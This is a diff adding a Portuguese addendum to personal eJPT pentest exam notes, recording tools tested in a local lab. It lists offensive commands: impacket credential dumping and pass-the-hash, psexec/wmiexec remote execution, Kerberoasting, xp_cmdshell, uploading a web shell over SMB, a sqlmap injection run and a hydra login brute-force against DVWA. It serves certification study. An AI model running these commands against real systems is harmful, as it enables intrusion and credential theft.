@@ -1021,6 +1021,155 @@ O exame roda no Kali da INE — esta máquina é apoio, não precisa de arsenal 
 Silêncio em Samba ≠ seguro; e "VULNERABLE" só aparece em Windows sem patch.
 Quando não houver veredito, o caminho é `smb-vuln-ms08-067` + tentativa do módulo + leitura do erro.
 
+---
+
+# K. ADENDO 19/DEZ — IMPACKET (novo) + smbclient RESTAURADO (executado hoje, 11:08–11:20)
+
+Tudo nesta seção foi **rodado de verdade** nesta máquina hoje. Nada aqui é "deveria funcionar".
+
+## K.1 — O arsenal ganhou 3 peças que faltavam
+
+| Peça | Onde | O que resolve |
+|---|---|---|
+| **impacket 0.13.1** | `~/venvs/pentest/bin` (já existia) + atalhos `~/bin/*-impacket` | SMB1, psexec, wmiexec, secretsdump, smbserver, AS-REP/Kerberoast, MSSQL |
+| **smbclient 4.19.5** | `~/bin/smbclient` (+ `rpcclient`, `smbtree`, `smbget`) | enumeração SMB no estilo que cai na prova (`-L`, `-N`, `use`, `get`) |
+| **`lab_health.py`** | `~/LIBERTUS/ejpt/lab_health.py` | checa e **conserta** o lab em 1 comando (ver K.7) |
+
+Atalhos já criados em `~/bin/` (não precisa lembrar do caminho do venv):
+`smbclient-impacket`, `psexec-impacket`, `wmiexec-impacket`, `smbexec-impacket`,
+`secretsdump-impacket`, `smbserver-impacket`, `GetNPUsers-impacket`.
+
+## K.2 — A regra que evita perder tempo no cenário A: **SMB1 morreu no smbclient**
+
+O Samba 4.19 **removeu o cliente SMB1**. `smbclient -m SMB1` responde:
+`WARNING: Ignoring invalid value 'SMB1' for parameter 'client max protocol'`
+e em alvo SMB1-only (o `smb-legacy` 172.28.77.11) morre com
+`NT_STATUS_CONNECTION_DISCONNECTED`, **mesmo com a senha certa**.
+
+| Alvo | ferramenta certa |
+|---|---|
+| SMB2/SMB3 (Windows moderno, Samba novo) | `smbclient -L //IP -N` (nativo) |
+| **SMB1-only** (Windows XP/2003, Samba antigo) | `smbclient-impacket -no-pass guest@IP` |
+
+Usar `smbclient.py` do impacket — validado hoje contra 172.28.77.11:
+
+```bash
+smbclient-impacket -no-pass guest@172.28.77.11
+# dentro do prompt:   shares        -> lista
+#                     use publico   -> seleciona
+#                     ls            -> lista arquivos
+#                     get leia-me.txt
+```
+
+Resultado real: shares **publico, financeiro, rh, IPC$** e `leia-me.txt` (29 bytes) listado.
+
+> Pegadinha medida: `-port` do `smbclient.py` **só aceita 139 ou 445**
+> (`invalid choice: '4455'`). Porta fora do padrão → use `-target-ip` ou deixe pro smbclient nativo.
+
+## K.3 — impacket: os comandos que caem na prova
+
+```bash
+# --- SMB: enumeração e dump remoto
+smbclient-impacket -no-pass guest@IP                      # anonymous / null session
+smbclient-impacket 'DOMINIO/user:senha@IP'                # autenticado
+secretsdump-impacket 'DOMINIO/user:senha@IP'              # SAM/LSA/NTDS (hashdump sem meterpreter)
+secretsdump-impacket -hashes :NTHASH user@IP              # pass-the-hash
+secretsdump-impacket -sam sam -system system LOCAL        # offline, a partir de arquivos baixados
+
+# --- Execução remota (quando o msf não vai ou a sessão é instável)
+psexec-impacket 'user:senha@IP'                           # SYSTEM, sem ruído de upload
+wmiexec-impacket 'user:senha@IP'                          # mais furtivo, sem binário
+smbexec-impacket 'user:senha@IP'                          # cmd.exe via serviço
+
+# --- AD (se o lab tiver DC; cai em questão de AD)
+GetNPUsers-impacket 'DOMINIO/' -usersfile users.txt -dc-ip DC -no-pass -format hashcat   # AS-REP roast
+GetUserSPNs-impacket 'DOMINIO/user:senha' -dc-ip DC -request                            # Kerberoast
+lookupsid.py 'guest@IP'                                   # enumera SIDs/usuários por IPC$
+rpcdump.py 'guest@IP'                                     # RPC endpoints
+
+# --- MSSQL (cenário que aparece no eJPT v2)
+mssqlclient-impacket 'sa:senha@IP' -windows-auth
+#   SQL> xp_cmdshell 'whoami'      (se habilitado)
+
+# --- Servir arquivo/SMB para o alvo (transferência e relay)
+smbserver-impacket -smb2support -port 4455 SHARE ~/pasta   # NÃO precisa root em porta alta
+#   no alvo Windows: \\LHOST@4455\SHARE\payload.exe
+```
+
+`smbserver-impacket` **sem `-port` falha com PermissionError** (445 < 1024, exige root — medido hoje).
+Use `-port 4455`/`-port 4445` e mande o alvo acessar `\\LHOST:4455\SHARE`.
+
+## K.4 — smbclient clássico (agora existe de novo) — o que a prova pede
+
+```bash
+smbclient -L //IP -N                        # lista shares (null session)
+smbclient -L //IP -U 'user%senha'           # lista shares autenticado
+smbclient //IP/share -N                     # entra no share
+smbclient //IP/share -U user%senha -c 'ls; get arquivo.txt; put shell.aspx'
+smbclient //IP/C$ -U 'Administrador%senha'  # admin share (Windows)
+# dentro do prompt:  cd  ls  get  put  mget  mput  recurse ON  prompt OFF  exit
+rpcclient -U '' -N IP                       # depois: enumdomusers / enumdomgroups / samdump2
+smbtree -N                                  # árvore de workgroup — descobre hosts SMB
+```
+(aviso cosmético `Can't load /etc/samba/smb.conf` não impede nada.)
+
+## K.5 — Validações reais desta noite (output que serve de referência)
+
+**sqlmap no DVWA (com sessão), 3 técnicas confirmadas em 1 min:**
+```bash
+# coletar PHPSESSID + security=low do login (admin/password) e:
+sqlmap -u "http://localhost:8080/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=<id>; security=low" --batch --level=1 --risk=1 --dbms=MySQL --technique=BEU
+# -> boolean-based blind  payload: id=1' OR NOT 1995=1995#
+# -> error-based (FLOOR)   -> UNION query (2 colunas)
+# -> back-end DBMS: MySQL >= 5.0 (MariaDB fork)
+```
+No exame: **primeiro pegar cookie/sessão, depois sqlmap.** Sem sessão o DVWA devolve login e o
+sqlmap diz "não injetável" — não é o alvo que é seguro, é a sessão que falta.
+Extrair: `--dbs` → `-D dvwa --tables` → `-D dvwa -T users --dump`.
+
+**hydra http-post-form — rodou end-to-end num app de teste (achou admin:senha123 em 1 s):**
+```bash
+hydra -l admin -P wordlists/ejpt_ssh_pass.txt IP -s 8080 \
+  http-post-form "/login:username=^USER^&password=^PASS^:F=Login failed"
+# [8080][http-post-form] login: admin  password: senha123
+```
+Sintaxe: `caminho:campo1=^USER^&campo2=^PASS^:F=texto_de_falha`. `F=` = falha; `S=` = sucesso
+(use `S=` quando a página de erro for desconhecida). Se o formulário tiver CSRF token, hydra
+quebra (token muda por sessão) → nesse caso é POST manual ou Burp Intruder, **não** insista no hydra.
+
+**Impacket SMB1 validado** contra `172.28.77.11` (shares + arquivo listados) — ver K.2.
+**smbserver-impacket validado** em `-port 4455` com `smbclient -N -p 4455 //127.0.0.1/TEST`.
+
+## K.6 — Nmap/versão de hoje (para citar com precisão se precisar)
+`nmap 7.993` · `msfconsole 6.4.126-dev` (PostgreSQL **conectado**: `db_status` → Connected) ·
+`hydra 9.8dev` (sem SSH/RDP — usar sshpass/msf) · `gobuster 3.8.2` ·
+`sqlmap (snap, avisa "outdated" — irrelevante)` · `nc OpenBSD 1.226` (sem `-e`) ·
+`john 1.9.0-jumbo` · `ffuf 2.1.0` · `nuclei 3.9.0` · `nikto 2.6.1` · `searchsploit` presente ·
+`proxychains4` presente · `sshpass` presente.
+
+## K.7 — Reparo do lab em 1 comando (o DVWA quebrou hoje — e eu consertei)
+
+```bash
+python3 ~/LIBERTUS/ejpt/lab_health.py          # checa e repara
+python3 ~/LIBERTUS/ejpt/lab_health.py --check  # só diagnostica
+```
+O que ele conserta (foi exatamente o que estava quebrado hoje):
+1. O **MariaDB dentro do container DVWA estava morto** → DVWA redirecionava para `/setup.php`
+   e o login `admin:password` falhava. Fix: `docker exec libertus-dvwa service mysql start`.
+2. O **banco `dvwa` nunca tinha sido criado** → `http://localhost:8080/setup.php` → botão
+   **Create / Reset Database** (o `lab_health.py` faz o POST com o `user_token` sozinho).
+
+Estado medido depois do reparo: DVWA login OK, página de SQLi OK, Juice Shop 200,
+SSH 2222 aberto, FTP 2121 aberto, SMB legacy/modern/relayable UP.
+
+## K.8 — Aviso de disco (não é detalhe: já derrubou serviço)
+`df -h /` → **100% usado, ~556 MB livres** (85 GB de 90 GB). O MariaDB do DVWA morrer sem
+espaço é o sintoma clássico. **Não instalar nada novo nem puxar imagem Docker** até o exame.
+Se precisar liberar: `docker container prune` (~150 MB, só containers parados) e
+`journalctl --user` / logs antigos são os alvos seguros.
+
+
 
 
 
